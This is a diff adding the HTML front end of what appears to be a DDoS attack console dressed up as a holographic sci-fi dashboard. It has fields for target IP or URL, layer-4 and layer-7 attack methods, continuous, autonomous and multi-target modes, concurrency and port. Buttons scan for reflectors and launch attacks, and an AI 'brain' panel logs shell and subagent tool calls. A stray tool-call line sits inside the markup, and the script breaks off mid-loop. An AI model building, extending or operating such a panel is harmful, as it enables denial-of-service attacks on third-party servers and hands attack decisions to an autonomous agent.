@@ -1,0 +1,2327 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HOLO-CONSOLE // 7级高燃同心拓扑与宇宙大爆炸系统</title>
+  <style>
+    :root {
+      --bg-color: #020611;
+      --panel-bg: rgba(6, 17, 38, 0.78);
+      --border-cyan: rgba(0, 240, 255, 0.36);
+      --cyan: #00f0ff;
+      --purple: #d946ef;
+      --green: #00ff9d;
+      --red: #ff2a5f;
+      --text-main: #d8f3ff;
+      --text-dim: #5c8aa6;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      user-select: none;
+    }
+
+    html, body {
+      width: 100%;
+      height: 100%;
+      background-color: var(--bg-color);
+      color: var(--text-main);
+      font-family: "Segoe UI", "PingFang SC", "Microsoft YaHei", monospace;
+      overflow: hidden;
+    }
+
+    body {
+      background-image:
+        radial-gradient(circle at 50% 50%, rgba(0, 125, 255, 0.16) 0%, transparent 66%),
+        linear-gradient(rgba(0, 240, 255, 0.03) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(0, 240, 255, 0.03) 1px, transparent 1px);
+      background-size: 100% 100%, 36px 36px, 36px 36px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding: 14px 22px;
+      position: relative;
+    }
+
+    #bgCircuitCanvas {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      pointer-events: none;
+      z-index: 1;
+    }
+
+    #bigBangOverlayCanvas {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      pointer-events: none;
+      z-index: 30;
+    }
+
+    .corner-bracket {
+      position: fixed;
+      width: 24px;
+      height: 24px;
+      border-color: rgba(0, 240, 255, 0.5);
+      border-style: solid;
+      pointer-events: none;
+      z-index: 20;
+    }
+    .cb-tl { top: 8px; left: 8px; border-width: 2px 0 0 2px; }
+    .cb-tr { top: 8px; right: 8px; border-width: 2px 2px 0 0; }
+    .cb-bl { bottom: 8px; left: 8px; border-width: 0 0 2px 2px; }
+    .cb-br { bottom: 8px; right: 8px; border-width: 0 2px 2px 0; }
+
+    header {
+      text-align: center;
+      position: relative;
+      z-index: 10;
+      padding-bottom: 8px;
+      border-bottom: 1px solid rgba(0, 240, 255, 0.24);
+      flex-shrink: 0;
+    }
+
+    header h1 {
+      font-size: 24px;
+      letter-spacing: 7px;
+      font-weight: 600;
+      color: #ffffff;
+      text-shadow: 0 0 14px var(--cyan), 0 0 28px rgba(0, 240, 255, 0.45);
+    }
+
+    header .sub-title {
+      font-size: 11px;
+      letter-spacing: 4px;
+      color: var(--cyan);
+      opacity: 0.88;
+      margin-top: 3px;
+    }
+
+    .main-grid {
+      flex: 1;
+      display: flex;
+      gap: 18px;
+      margin: 12px 0;
+      position: relative;
+      z-index: 5;
+      min-height: 0;
+    }
+
+    .side-col {
+      width: 315px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      flex-shrink: 0;
+      min-height: 0;
+    }
+
+    .panel {
+      background: var(--panel-bg);
+      border: 1px solid var(--border-cyan);
+      border-radius: 4px;
+      padding: 12px 14px;
+      box-shadow: inset 0 0 22px rgba(0, 240, 255, 0.06), 0 4px 20px rgba(0, 0, 0, 0.6);
+      backdrop-filter: blur(8px);
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .panel::before {
+      content: "";
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%; height: 2px;
+      background: linear-gradient(90deg, transparent, var(--cyan), var(--purple), transparent);
+    }
+
+    .panel-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-size: 13px;
+      font-weight: bold;
+      letter-spacing: 1px;
+      color: var(--cyan);
+      padding-bottom: 8px;
+      margin-bottom: 8px;
+      border-bottom: 1px solid rgba(0, 240, 255, 0.16);
+      flex-shrink: 0;
+    }
+
+    .badge {
+      font-size: 10px;
+      padding: 2px 7px;
+      border-radius: 3px;
+      background: rgba(0, 240, 255, 0.14);
+      border: 1px solid var(--cyan);
+      color: var(--cyan);
+    }
+
+    .node-list {
+      flex: 1;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 5px;
+      padding-right: 2px;
+    }
+    .node-list::-webkit-scrollbar { width: 3px; }
+    .node-list::-webkit-scrollbar-thumb { background: rgba(0, 240, 255, 0.3); }
+
+    .node-item {
+      display: flex;
+      flex-direction: column;
+      gap: 3px;
+      padding: 5px 8px;
+      background: rgba(0, 18, 40, 0.68);
+      border-left: 2px solid var(--green);
+      border-radius: 2px;
+      font-size: 11px;
+      transition: all 0.3s;
+    }
+
+    .node-item.active {
+      border-left-color: var(--purple);
+      background: rgba(217, 70, 239, 0.16);
+    }
+
+    .node-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .node-name {
+      color: #e6f7ff;
+      font-weight: 500;
+    }
+
+    .node-ip {
+      color: var(--text-dim);
+      font-size: 10px;
+    }
+
+    .node-bar-bg {
+      width: 100%;
+      height: 2px;
+      background: rgba(255, 255, 255, 0.08);
+    }
+
+    .node-bar-fill {
+      height: 100%;
+      background: var(--green);
+      transition: width 0.4s, background 0.4s;
+    }
+
+    .node-item.active .node-bar-fill {
+      background: var(--purple);
+    }
+
+    .log-box {
+      flex: 1;
+      font-size: 11px;
+      line-height: 1.55;
+      color: #8cc4de;
+      display: flex;
+      flex-direction: column;
+      justify-content: flex-end;
+      overflow: hidden;
+      margin-bottom: 6px;
+    }
+
+    #waveCanvas {
+      width: 100%;
+      height: 38px;
+      border-top: 1px solid rgba(0, 240, 255, 0.15);
+      flex-shrink: 0;
+      display: block;
+    }
+
+    .param-row {
+      margin-bottom: 8px;
+      font-size: 11px;
+    }
+
+    .param-row label {
+      display: flex;
+      justify-content: space-between;
+      color: var(--text-dim);
+      margin-bottom: 3px;
+    }
+
+    .param-box {
+      background: rgba(0, 12, 28, 0.85);
+      border: 1px solid rgba(0, 240, 255, 0.25);
+      color: var(--cyan);
+      padding: 5px 10px;
+      border-radius: 3px;
+      font-family: monospace;
+      font-size: 12px;
+    }
+
+    .gear-pips {
+      display: grid;
+      grid-template-columns: repeat(7, 1fr);
+      gap: 4px;
+      margin-top: 4px;
+    }
+    .pip {
+      height: 6px;
+      border-radius: 2px;
+      background: rgba(255, 255, 255, 0.1);
+      border: 1px solid rgba(0, 240, 255, 0.2);
+      transition: all 0.25s;
+    }
+    .pip.on {
+      background: linear-gradient(90deg, var(--cyan), var(--purple));
+      border-color: #ffffff;
+      box-shadow: 0 0 8px var(--cyan);
+    }
+
+    .metrics-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 8px;
+      margin-bottom: 8px;
+      flex-shrink: 0;
+    }
+
+    .metric-card {
+      background: rgba(0, 15, 35, 0.7);
+      border: 1px solid rgba(0, 240, 255, 0.18);
+      padding: 7px 6px;
+      border-radius: 4px;
+      text-align: center;
+    }
+
+    .metric-val {
+      font-size: 16px;
+      font-weight: bold;
+      color: #ffffff;
+      text-shadow: 0 0 8px var(--cyan);
+    }
+
+    .metric-label {
+      font-size: 10px;
+      color: var(--text-dim);
+      margin-top: 2px;
+    }
+
+    #telemetryCanvas {
+      flex: 1;
+      width: 100%;
+      min-height: 55px;
+      background: rgba(0, 10, 24, 0.5);
+      border: 1px solid rgba(0, 240, 255, 0.15);
+      border-radius: 3px;
+      display: block;
+    }
+
+    /* 中央舞台：改为上下结构，底部留出表单独立插槽 */
+    .center-stage {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      position: relative;
+      min-width: 340px;
+      min-height: 340px;
+      gap: 10px;
+    }
+
+    /* 上半部分：全息同心核心画布自适应区域 */
+    .canvas-wrapper {
+      flex: 1;
+      position: relative;
+      min-height: 220px;
+    }
+
+    #holoCanvas {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      display: block;
+      cursor: pointer;
+      z-index: 2;
+    }
+
+    .stage-hud {
+      position: absolute;
+      bottom: 4px;
+      left: 50%;
+      transform: translateX(-50%);
+      text-align: center;
+      background: rgba(3, 12, 28, 0.86);
+      border: 1px solid rgba(0, 240, 255, 0.35);
+      padding: 5px 20px;
+      border-radius: 20px;
+      pointer-events: none;
+      white-space: nowrap;
+      z-index: 4;
+      box-shadow: 0 0 15px rgba(0, 240, 255, 0.15);
+    }
+
+    .stage-title {
+      font-size: 12px;
+      font-weight: bold;
+      letter-spacing: 2px;
+      color: var(--cyan);
+    }
+
+    .stage-desc {
+      font-size: 10px;
+      color: #7ca8c4;
+      margin-top: 1px;
+    }
+
+    /* 下半部分：为你的表单预留的独立空间（可直接修改 min-height 适配表单高度） */
+    .center-form-slot {
+      position: relative;
+      z-index: 15;
+      min-height: 115px;
+      flex-shrink: 0;
+      background: rgba(6, 17, 38, 0.78);
+      border: 1px dashed rgba(0, 240, 255, 0.38);
+      border-radius: 6px;
+      padding: 12px 16px;
+      backdrop-filter: blur(8px);
+      box-shadow: inset 0 0 20px rgba(0, 240, 255, 0.05), 0 4px 18px rgba(0, 0, 0, 0.55);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: var(--text-dim);
+      font-size: 12px;
+      letter-spacing: 1px;
+    }
+
+    /* 确保未来放入表单内的输入框可正常选中文本 */
+    .center-form-slot input,
+    .center-form-slot textarea,
+    .center-form-slot select {
+      user-select: text;
+    }
+
+    footer {
+      display: flex;
+      justify-content: center;
+      gap: 14px;
+      position: relative;
+      z-index: 10;
+      padding-top: 2px;
+      flex-shrink: 0;
+    }
+
+    .btn {
+      padding: 9px 20px;
+      font-size: 13px;
+      font-weight: bold;
+      letter-spacing: 2px;
+      color: #ffffff;
+      background: rgba(8, 28, 58, 0.9);
+      border: 1px solid var(--cyan);
+      border-radius: 4px;
+      cursor: pointer;
+      transition: all 0.2s;
+      box-shadow: 0 0 10px rgba(0, 240, 255, 0.18);
+    }
+
+    .btn:hover {
+      background: rgba(0, 240, 255, 0.22);
+      box-shadow: 0 0 18px rgba(0, 240, 255, 0.55);
+      transform: translateY(-1px);
+    }
+
+    .btn-evolve {
+      border-color: var(--green);
+      color: var(--green);
+      box-shadow: 0 0 12px rgba(0, 255, 157, 0.22);
+    }
+
+    .btn-evolve:hover {
+      background: rgba(0, 255, 157, 0.2);
+      box-shadow: 0 0 22px rgba(0, 255, 157, 0.6);
+    }
+
+    .btn-devolve {
+      border-color: #fbbf24;
+      color: #fbbf24;
+    }
+
+    .btn-reset {
+      border-color: var(--red);
+      color: var(--red);
+    }
+
+    .btn-reset:hover {
+      background: rgba(255, 42, 95, 0.2);
+    }
+
+    .btn-theme {
+      border-color: var(--purple);
+      color: #e299ff;
+    }
+    /* ===== 手机端响应式布局 ===== */
+  @media (max-width: 768px) {
+    /* 表单行改为竖排堆叠 */
+    .center-form-slot,
+    .center-form-slot div[id],
+    div[style*="display:flex"] {
+      flex-direction: column !important;
+      align-items: stretch !important;
+      flex: none !important;
+      width: 100% !important;
+    }
+    .param-row {
+      flex: none !important;
+      width: 100% !important;
+      margin-bottom: 10px !important;
+    }
+    /* 输入控件变大, 适合手指点 */
+    .param-box, .center-form-slot input, .center-form-slot select, .center-form-slot textarea {
+      font-size: 16px !important;
+      padding: 12px !important;
+      min-height: 44px !important;
+    }
+    .param-row label { font-size: 14px !important; }
+    /* 按钮变大换行 */
+    footer { flex-wrap: wrap !important; gap: 10px !important; }
+    footer .btn { font-size: 16px !important; padding: 14px 16px !important; width: 100% !important; }
+    /* 中央动画舞台缩小, 给表单让空间 */
+    .stage, .stage-hud { max-height: 200px !important; }
+    .stage-title { font-size: 14px !important; }
+    .stage-desc { font-size: 12px !important; }
+    /* 面板和日志堆叠占满宽度 */
+    .panel, .node-item, .log-box { width: 100% !important; min-width: 0 !important; }
+    .log-box { font-size: 13px !important; min-height: 120px !important; }
+    /* 整体内边距收紧 */
+    body { padding: 8px !important; }
+  }
+</style>
+<style>body{background:#000!important;min-height:100vh!important;overflow:auto!important;padding-bottom:50px!important;} .center-form-slot{height:auto!important;min-height:100%!important;padding-bottom:20px!important;} .param-row{display:flex!important;flex-direction:column!important;align-items:flex-start!important;width:100%!important;margin-bottom:12px!important;flex:none!important;} .param-row label{width:100%!important;margin-bottom:4px!important;display:block!important;text-align:left!important;} .param-row input,.param-row select,.param-row textarea{width:100%!important;box-sizing:border-box!important;display:block!important;}</style><style>.param-row{display:block!important;width:100%!important;margin-bottom:15px!important;height:auto!important;} .param-row input,.param-row select,.param-row textarea{width:100%!important;display:block!important;box-sizing:border-box!important;margin-top:5px!important;} .center-stage,.canvas-wrapper{height:auto!important;min-height:100%!important;} body{background:#000!important;overflow-y:auto!important;}</style></head>
+<body>
+
+  <div class="corner-bracket cb-tl"></div>
+  <div class="corner-bracket cb-tr"></div>
+  <div class="corner-bracket cb-bl"></div>
+  <div class="corner-bracket cb-br"></div>
+
+  <canvas id="bgCircuitCanvas"></canvas>
+  <canvas id="bigBangOverlayCanvas"></canvas>
+
+  <header>
+    <h1>HOLO-CONSOLE INTERFACE</h1>
+    <div class="sub-title">7-STAGE CONCENTRIC TOPOLOGY & BIG-BANG SINGULARITY // 七阶高燃同心进化系统</div>
+  </header>
+
+  <div class="main-grid" id="mainGrid">
+    <!-- 左侧栏 -->
+    <div class="side-col" id="leftCol">
+      <div class="panel" style="flex: 1.35;">
+        <div class="panel-header">
+          <span>算力节点阵列</span>
+          <span class="badge" id="nodeBadge">节点待检查</span>
+        </div>
+        <div class="param-box" id="nodeMetricLine" style="min-height:20px;font-size:10px;color:#8cc4de;margin:0 0 4px 0;text-align:left;">总请求 0 · 速率 0 rps · OK 0/FAIL 0</div>
+        <div class="node-list" id="nodeList"></div>
+      </div>
+
+      <div class="panel" style="flex: 0.95;">
+        <div class="panel-header">
+          <span>进化演算日志</span>
+          <span class="badge" id="backendBadge">后端待检查</span>
+        </div>
+        <div class="log-box" id="logBox"></div>
+        <canvas id="waveCanvas"></canvas>
+      </div>
+    </div>
+
+    <!-- 中央旋转进化主舞台 + 底部表单预留空间 -->
+    <div class="center-stage" id="centerStage">
+      <!-- 上半部分：自适应画布舞台 -->
+      <div class="canvas-wrapper" id="canvasWrapper">
+        <canvas id="holoCanvas"></canvas>
+        <div class="stage-hud">
+          <div class="stage-title" id="hudStageTitle">LEVEL 01 / 07 // 等离子脉冲奇点</div>
+          tool: "run_shell",
+          <div class="stage-desc" id="hudStageDesc">高能等离子电弧 + 反向能量弧与双层微刻度内环</div>
+        </div>
+      </div>
+
+      <!-- 下半部分：表单预留插槽（直接在此 div 内接入你的表单即可） -->
+      <div class="center-form-slot" id="formSlot" style="flex-direction:column;align-items:stretch;gap:6px;">
+        <div style="display:flex;gap:6px;align-items:center;width:100%;">
+          <div class="param-row" style="flex:2;margin-bottom:0;"><label><span>目标</span></label><input class="param-box" id="atkTarget" placeholder="L4填IP / L7填http(s)://" style="width:100%;" /><textarea class="param-box" id="atkTargets" rows="4" placeholder="多目标模式：一行一个（也可用逗号/空格分隔）。格式 IP:端口 或 域名:端口（如 1.1.1.1:80、example.com:443），不写端口则用上方默认端口" style="width:100%;display:none;resize:vertical;"></textarea></div>
+          <div class="param-row" style="flex:1.2;margin-bottom:0;"><label><span>方法</span></label><select class="param-box" id="atkMethod" style="width:100%;"><optgroup label="L4 四层"></optgroup><optgroup label="L7 七层"></optgroup></select></div>
+          <div class="param-row" style="flex:1.2;margin-bottom:0;"><label><span>作战类型</span></label><select class="param-box" id="atkMode" style="width:100%;"><option value="single">单次</option><option value="smart">智能</option><option value="autonomous">自主</option><option value="continuous">持续</option><option value="multi">多目标</option></select></div>
+        </div>
+        <div style="display:flex;gap:6px;align-items:center;width:100%;">
+          <div class="param-row" style="flex:1;margin-bottom:0;"><label><span>时长(s)</span></label><input class="param-box" id="atkDuration" type="number" value="30" min="1" style="width:100%;" /></div>
+          <div class="param-row" style="flex:1;margin-bottom:0;"><label><span>并发</span></label><input class="param-box" id="atkThreads" type="number" value="4" min="1" style="width:100%;" /></div>
+          <div class="param-row" style="flex:1;margin-bottom:0;"><label><span>端口</span></label><input class="param-box" id="atkPort" type="number" value="80" min="1" max="65535" style="width:100%;" /></div>
+        </div>
+        <div style="display:flex;gap:6px;align-items:center;width:100%;">
+          <div class="param-row" style="flex:1;margin-bottom:0;"><label><span>自定义请求头</span></label><input class="param-box" id="atkHeaders" placeholder="每行 Key: Value（可选）" style="width:100%;" /></div>
+        </div>
+        <div style="display:flex;gap:6px;align-items:center;width:100%;justify-content:center;">
+          <span id="atkInfo" style="font-size:11px;color:#00ff9d;letter-spacing:1px;">待命 — 未发起攻击</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- 右侧栏 -->
+    <div class="side-col" id="rightCol">
+      <div class="panel" style="flex: 1.05;">
+        <div class="panel-header">
+          <span>NML 系统信息 (SYS)</span>
+          <span class="badge" id="rpmBadge">V2.0</span>
+        </div>
+        <div class="param-row">
+          <label><span>当前版本 (VERSION)</span><span id="genText">V2.0</span></label>
+          <input class="param-box" id="genInput" readonly value="NML v2.0 // GO-BACKEND" style="width:100%;" />
+        </div>
+        <div class="param-row">
+          <label><span>功能模块 (FEATURES)</span><span id="progText">7 / 7</span></label>
+          <div class="gear-pips" id="gearPips">
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+            <div class="pip on"></div>
+          </div>
+        </div>
+        <div class="param-row">
+          <label><span>核心能力 (CORE)</span><span id="ringsText">ONLINE</span></label>
+          <input class="param-box" id="geoInput" readonly value="GO + RUST + 52METHOD + DEEPSEEK" style="width:100%;" />
+        </div>
+      </div>
+
+      <div class="panel" style="flex: 0.9;">
+        <div class="panel-header">
+          <span>大脑状态 (BRAIN)</span>
+          <span class="badge" style="color:#d946ef;border-color:#d946ef;">LIVE</span>
+        </div>
+
+        <div class="param-row" style="margin-bottom:5px;">
+          <label><span>对话</span></label>
+          <div class="param-box" id="brainChatBox" style="min-height:140px;max-height:220px;overflow-y:auto;font-size:11px;line-height:1.5;text-align:left;background:#06121f;padding:6px;color:#cfe8ff;">
+            <div style="color:#5c8aa6;">— 跟大脑对话，它真的会查、会做、会记 —</div>
+          </div>
+        </div>
+        <div class="param-row" style="margin-bottom:5px;display:flex;gap:4px;">
+          <input type="text" id="brainChatInput" placeholder="跟大脑说…（回车或发送）" style="flex:1;font-size:13px;padding:8px 10px;background:rgba(0,12,28,0.9);border:1px solid rgba(0,240,255,0.4);color:#cfe8ff;border-radius:3px;outline:none;cursor:text;pointer-events:auto;" />
+          <button class="btn" id="btnBrainSend" style="font-size:12px;padding:6px 10px;">发送</button>
+        </div>
+
+        <div class="param-row" style="margin-bottom:5px;">
+          <label><span>当前目标 (GOAL)</span></label>
+          <div class="param-box" id="brainCurGoal" style="min-height:20px;font-size:11px;color:#d946ef;">（空）大脑尚未记录目标</div>
+        </div>
+        <div class="param-row" style="margin-bottom:5px;">
+          <label><span>进展 (PROGRESS)</span></label>
+          <div class="param-box" id="brainCurProg" style="min-height:20px;font-size:11px;color:#00ff9d;">—</div>
+        </div>
+        <div class="param-row" style="margin-bottom:5px;">
+          <label><span>最近工具调用 (TOOLS)</span></label>
+          <div class="param-box" id="brainToolHist" style="min-height:30px;font-size:10px;line-height:1.5;color:#8cc4de;">暂无工具调用</div>
+        </div>
+        <div class="param-row" style="margin-bottom:0;">
+          <label><span>工作流 (WORKFLOW)</span><span id="brainWfCnt" style="color:#5c8aa6;">0 步</span></label>
+          <div class="param-box" id="brainWorkflow" style="min-height:20px;font-size:10px;line-height:1.5;color:#8cc4de;">无</div>
+        </div>
+        <div class="param-row" style="margin-bottom:4px;">
+          <label><span>状态码 (STATUS)</span></label>
+          <div class="param-box" id="statusCodes" style="min-height:22px;font-size:10px;">-- 无攻击 --</div>
+        </div>
+        <canvas id="telemetryCanvas"></canvas>
+      </div>
+    </div>
+  </div>
+
+  <footer>
+    <button class="btn btn-theme" id="btnTheme">切换光谱</button>
+    <button class="btn btn-devolve" id="btnDevolve">降阶 -1</button>
+    <button class="btn" id="btnScanReflect">扫描反射器</button>
+    <button class="btn btn-reset" id="btnStopScan">停止扫描</button>
+    <button class="btn btn-evolve" id="btnEvolve">智能探测目标</button>
+    <button class="btn btn-evolve" id="btnAuto">发起攻击</button>
+    <button class="btn" id="btnBrain">大脑对话</button>
+    <button class="btn btn-reset" id="btnReset">停止 · 坍缩</button>
+  </footer>
+
+  <script>
+    (function () {
+      var nodesData = [
+        { name: "node-alpha-01", ip: "176.68.149.11", load: 20 },
+        { name: "node-beta-02", ip: "176.68.149.12", load: 25 },
+        { name: "node-gamma-03", ip: "176.68.149.13", load: 18 },
+        { name: "node-delta-04", ip: "176.68.149.14", load: 32 },
+        { name: "node-epsilon-05", ip: "176.68.149.15", load: 24 },
+        { name: "node-zeta-06", ip: "176.68.149.16", load: 29 },
+        { name: "node-eta-07", ip: "176.68.149.17", load: 21 },
+        { name: "node-theta-08", ip: "176.68.149.18", load: 34 },
+        { name: "node-iota-09", ip: "176.68.149.19", load: 23 },
+        { name: "node-kappa-10", ip: "176.68.149.20", load: 28 }
+      ];
+
+      var nodeListEl = document.getElementById("nodeList");
+      for (var i = 0; i < nodesData.length; i++) {
+        var n = nodesData[i];
+        var div = document.createElement("div");
+        div.className = "node-item";
+        div.innerHTML =
+          "<div class='node-top'>" +
+          "<span class='node-name'>● " + n.name + "</span>" +
+          "<span class='node-ip'>" + n.ip + "</span>" +
+          "</div>" +
+          "<div class='node-bar-bg'><div class='node-bar-fill' style='width:" + n.load + "%'></div></div>";
+        nodeListEl.appendChild(div);
+      }
+
+      var logBox = document.getElementById("logBox");
+      function pushLog(msg) {
+        var d = new Date();
+        var t = d.toTimeString().split(" ")[0];
+        var line = document.createElement("div");
+        line.innerHTML = "<span style='color:#00f0ff'>[" + t + "]</span> " + msg;
+        logBox.appendChild(line);
+        if (logBox.children.length > 5) {
+          logBox.removeChild(logBox.firstChild);
+        }
+      }
+      pushLog("高能同心全息引擎已激活，底部表单区已就绪。");
+
+      // 绑定到上半部分独立的画布容器，确保底部留出空间时核心自动居中不偏移
+      var stageEl = document.getElementById("canvasWrapper");
+      var canvas = document.getElementById("holoCanvas");
+      var ctx = canvas.getContext("2d");
+
+      var bgCanvas = document.getElementById("bgCircuitCanvas");
+      var bgCtx = bgCanvas.getContext("2d");
+
+      var bangCanvas = document.getElementById("bigBangOverlayCanvas");
+      var bangCtx = bangCanvas.getContext("2d");
+
+      var waveCanvas = document.getElementById("waveCanvas");
+      var waveCtx = waveCanvas.getContext("2d");
+
+      var teleCanvas = document.getElementById("telemetryCanvas");
+      var teleCtx = teleCanvas.getContext("2d");
+
+      var width = 600, height = 400, cx = 300, cy = 185, maxR = 180;
+
+      function syncCanvasSizes() {
+        var rect = stageEl.getBoundingClientRect();
+        var w = Math.floor(rect.width);
+        var h = Math.floor(rect.height);
+        if (w > 20 && h > 20 && (canvas.width !== w || canvas.height !== h)) {
+          canvas.width = w;
+          canvas.height = h;
+          width = w;
+          height = h;
+          cx = w / 2;
+          cy = h / 2 - 16;
+          maxR = Math.max(115, Math.min(w, h) * 0.45);
+        }
+
+        var vw = window.innerWidth;
+        var vh = window.innerHeight;
+        if (bgCanvas.width !== vw || bgCanvas.height !== vh) {
+          bgCanvas.width = vw;
+          bgCanvas.height = vh;
+        }
+        if (bangCanvas.width !== vw || bangCanvas.height !== vh) {
+          bangCanvas.width = vw;
+          bangCanvas.height = vh;
+        }
+
+        var wRect = waveCanvas.getBoundingClientRect();
+        if (wRect.width > 10 && (waveCanvas.width !== Math.floor(wRect.width) || waveCanvas.height !== Math.floor(wRect.height))) {
+          waveCanvas.width = Math.floor(wRect.width);
+          waveCanvas.height = Math.floor(wRect.height);
+        }
+
+        var tRect = teleCanvas.getBoundingClientRect();
+        if (tRect.width > 10 && (teleCanvas.width !== Math.floor(tRect.width) || teleCanvas.height !== Math.floor(tRect.height))) {
+          teleCanvas.width = Math.floor(tRect.width);
+          teleCanvas.height = Math.floor(tRect.height);
+        }
+      }
+
+      syncCanvasSizes();
+      window.addEventListener("resize", syncCanvasSizes);
+      if (window.ResizeObserver) {
+        new ResizeObserver(syncCanvasSizes).observe(stageEl);
+      }
+
+      var MAX_GEAR = 6;
+      var currentEvo = 0;
+      var evoVelocity = 0;
+      var targetEvo = 0;
+      var autoEvolve = false;
+      var themeIndex = 0;
+
+      var bigBang = {
+        active: false,
+        t: 0,
+        duration: 2.2
+      };
+
+      var themes = [
+        { primary: "#00f0ff", secondary: "#d946ef", deepBlue: "#0284c7", core: "#ffffff", glow: "rgba(0, 240, 255, 0.55)" },
+        { primary: "#00ff9d", secondary: "#00b8ff", deepBlue: "#0369a1", core: "#ecfdf5", glow: "rgba(0, 255, 157, 0.55)" },
+        { primary: "#fbbf24", secondary: "#f43f5e", deepBlue: "#b45309", core: "#fffbeb", glow: "rgba(251, 191, 36, 0.55)" }
+      ];
+
+      var stageInfos = [
+        {
+          title: "LEVEL 01 / 07 // 等离子脉冲奇点",
+          desc: "高能等离子电弧 + 反向能量弧与双层微刻度内环",
+          gen: "RING-01 // PLASMA_SINGULARITY_CORE",
+          geo: "PLASMA-ARC-DIAL",
+          rings: "1 RING",
+          power: "1.42 TW",
+          nodes: "16"
+        },
+        {
+          title: "LEVEL 02 / 07 // 辐射晶格与正交 3D 陀螺仪",
+          tool: "read_file",
+          desc: "16格辐射扇形环 + 六边形晶格与双轴 3D 倾斜陀螺仪光轨",
+          gen: "RING-02 // HEX_3D_GIMBAL_GRID",
+          geo: "SECTOR-GIMBAL-V2",
+          rings: "2 RINGS",
+          power: "4.80 TW",
+          nodes: "32"
+        },
+        {
+          title: "LEVEL 03 / 07 // 双向箭羽涡轮与高速粒子流",
+          tool: "edit_file",
+          desc: "分组高速流动的 >>>>>>> 箭羽流 + 环绕星尘粒子涡旋",
+          gen: "RING-03 // CHEVRON_VORTEX_BAND",
+          geo: "CHEVRON-TURBINE-V3",
+          rings: "3 RINGS",
+          power: "11.5 TW",
+          nodes: "48"
+        },
+        {
+          title: "LEVEL 04 / 07 // 24齿机械齿轮与卫星锁相阵列",
+          tool: "web_search",
+          desc: "重型梯形齿轮 + 局部密刻度弧 + 4颗自转全息卫星方舱",
+          gen: "RING-04 // GEAR_SATELLITE_ARRAY",
+          geo: "24T-GEAR-SATELLITE",
+          rings: "4 RINGS",
+          power: "22.4 TW",
+          nodes: "72"
+        },
+        {
+          title: "LEVEL 05 / 07 // 三轨同心光环与高密方块矩阵",
+          tool: "spawn_subagent",
+          desc: "三道高亮同心光轨 + 错落发光矩形块 + 十二边形外围护盾预演",
+          gen: "RING-05 // TRIPLE_TRACK_MATRIX",
+          geo: "ORBIT-BLOCKS-DODECA",
+          rings: "5 RINGS",
+          power: "38.9 TW",
+          nodes: "96"
+        },
+        {
+          title: "LEVEL 06 / 07 // 交错建筑网格与圆点电路（图1完全体）",
+          tool: "set_goal",
+          desc: "高低交错矩形网格装甲 + 四向圆点电路与全屏神经束",
+          gen: "RING-06 // ARCHITECT_CIRCUIT_HUD",
+          geo: "INTERLOCK-GRID-V6",
+          rings: "6 RINGS",
+          power: "64.0 TW",
+          nodes: "128"
+        },
+        {
+          title: "LEVEL 07 / 07 // 宇宙大爆炸 · 紫青超频圣光 [MAX]",
+          tool: "run_workflow",
+          desc: "奇点大爆炸横扫全屏后冷却锁定紫青超频双环",
+          gen: "RING-07 // BIG_BANG_OMEGA_CORONA",
+          geo: "PURPLE-CYAN-SINGULARITY",
+          rings: "7 RINGS [MAX]",
+          power: "99.9 TW",
+          nodes: "256"
+        }
+      ];
+
+      var angle1 = 0, angle2 = 0, angle3 = 0, angle4 = 0, pulsePhase = 0;
+      var shockwaves = [];
+      var bangSparks = [];
+      var orbitParticles = [];
+      var teleHistory = [];
+      for (var k = 0; k < 45; k++) teleHistory.push(0.18);
+
+      for (var p = 0; p < 85; p++) {
+        orbitParticles.push({
+          angle: Math.random() * Math.PI * 2,
+          distRatio: 0.18 + Math.random() * 0.65,
+          speed: (0.55 + Math.random() * 1.25) * (Math.random() > 0.5 ? 1 : -1),
+          size: 1.3 + Math.random() * 2.0,
+          minStage: (p / 85) * 4.2
+        });
+      }
+
+      function spawnShockwave() {
+        shockwaves.push({ r: maxR * 0.12, alpha: 1.0, width: 3.8 });
+        shockwaves.push({ r: maxR * 0.06, alpha: 0.75, width: 2.0 });
+      }
+
+      function triggerBigBang() {
+        bigBang.active = true;
+        bigBang.t = 0;
+        bangSparks = [];
+        for (var i = 0; i < 160; i++) {
+          var a = Math.random() * Math.PI * 2;
+          var spd = 280 + Math.random() * 1150;
+          bangSparks.push({
+            angle: a,
+            dist: 5 + Math.random() * 25,
+            speed: spd,
+            size: 1.5 + Math.random() * 3.2,
+            isPurple: Math.random() > 0.45
+          });
+        }
+      }
+
+      function updateUI() {
+        var idx = Math.round(targetEvo);
+        var info = stageInfos[idx];
+        document.getElementById("hudStageTitle").innerText = info.title;
+        document.getElementById("hudStageDesc").innerText = info.desc + "  |  🧠工具: " + (info.tool || "—");
+        // 遥测面板(metricEnergy/metricNodes/metricDim)已交给攻击数据展示, 动画不再覆盖
+
+        var pips = document.querySelectorAll("#gearPips .pip");
+        for (var g = 0; g < pips.length; g++) {
+          if (g <= idx) pips[g].classList.add("on");
+          else pips[g].classList.remove("on");
+        }
+
+        var items = document.querySelectorAll(".node-item");
+        var fills = document.querySelectorAll(".node-bar-fill");
+        var activeCount = Math.min(10, Math.round(((idx + 1) / 7) * 10));
+        for (var i = 0; i < items.length; i++) {
